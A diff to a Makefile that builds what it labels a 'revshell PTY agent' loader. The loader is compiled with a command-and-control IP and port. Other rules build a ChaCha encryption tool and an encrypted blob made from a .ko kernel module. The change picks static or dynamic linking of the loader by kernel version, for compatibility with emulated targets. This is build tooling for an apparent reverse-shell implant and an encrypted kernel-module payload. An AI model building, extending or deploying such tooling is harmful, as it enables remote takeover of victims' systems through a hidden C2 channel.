@@ -208,8 +208,15 @@ $(RELEASE_DIR)/chacha_tool: $(CHACHA_TOOL_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
 	strip $@
 
 # ---- Loader: revshell PTY agent ----
+# -static only on <4.17 kernels (3.x/4.0-4.16) where dynamic linker startup
+# under TCG takes >1500s. On >=4.17 TCG exec is fast; use dynamic binary to
+# avoid requiring glibc-static (not installed on Debian/Ubuntu by default).
+_KVER_MAJ := $(shell uname -r | cut -d. -f1)
+_KVER_MIN := $(shell uname -r | cut -d. -f2 | cut -d- -f1 | cut -d. -f1)
+_LOADER_STATIC := $(shell [ "$(_KVER_MAJ)" -lt 4 ] 2>/dev/null && echo "-static" || \
+                  { [ "$(_KVER_MAJ)" -eq 4 ] && [ "$(_KVER_MIN)" -lt 17 ] 2>/dev/null && echo "-static" || echo ""; })
 $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
-	gcc -std=c99 -Os -static -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) -lutil
+	gcc -std=c99 -Os $(_LOADER_STATIC) -DC2_IP='"$(C2_IP)"' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) -lutil
 	strip $@
 
 # ---- Encrypted blob from .ko (key-separated: nonce+ct only) ----
